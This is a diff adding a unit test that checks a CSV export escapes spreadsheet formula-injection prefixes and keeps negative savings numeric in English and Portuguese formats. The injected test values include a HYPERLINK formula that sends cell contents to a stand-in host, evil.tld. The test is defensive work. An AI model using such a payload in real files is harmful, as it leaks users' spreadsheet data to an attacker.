@@ -304,4 +304,36 @@ describe("CSV export", () => {
     expect(line).toContain(`;${row.firstYear.total.toFixed(2).replace(".", ",")};`);
     expect(line.endsWith(";https://example.com/offer")).toBe(true);
   });
+
+  it("neutralizes formula prefixes while keeping negative savings numeric in both dot and comma locales", () => {
+    const base = view({ myTariff: { powerPerDay: 0.01, energy: [0.01] } }).results[0];
+    const row = {
+      ...base,
+      saving: -25.5,
+      offer: {
+        ...base.offer,
+        name: '=HYPERLINK("https://evil.tld?x="&A1,"Click")',
+        links: { offer: "+https://example.com/offer" },
+      },
+    };
+    const injectedLabels = {
+      ...LABELS,
+      supplierOf: () => "=1+1",
+      basisOf: () => " @SUM(A1)",
+    };
+
+    const enCsv = comparisonCsv([row], "en", injectedLabels);
+    const [, enLine] = enCsv.replace(/^\uFEFF/, "").trimEnd().split("\r\n");
+    expect(enLine).toContain(",'=1+1,");
+    expect(enLine).toContain('"\'=HYPERLINK(""https://evil.tld?x=""&A1,""Click"")"');
+    expect(enLine).toContain(",' @SUM(A1),");
+    expect(enLine).toContain(",-25.50,");
+    expect(enLine.endsWith(",'+https://example.com/offer")).toBe(true);
+
+    const ptCsv = comparisonCsv([row], "pt", injectedLabels);
+    const [, ptLine] = ptCsv.replace(/^\uFEFF/, "").trimEnd().split("\r\n");
+    expect(ptLine).toContain(";'=1+1;");
+    expect(ptLine).toContain(";-25,50;");
+    expect(ptLine.endsWith(";'+https://example.com/offer")).toBe(true);
+  });
 });
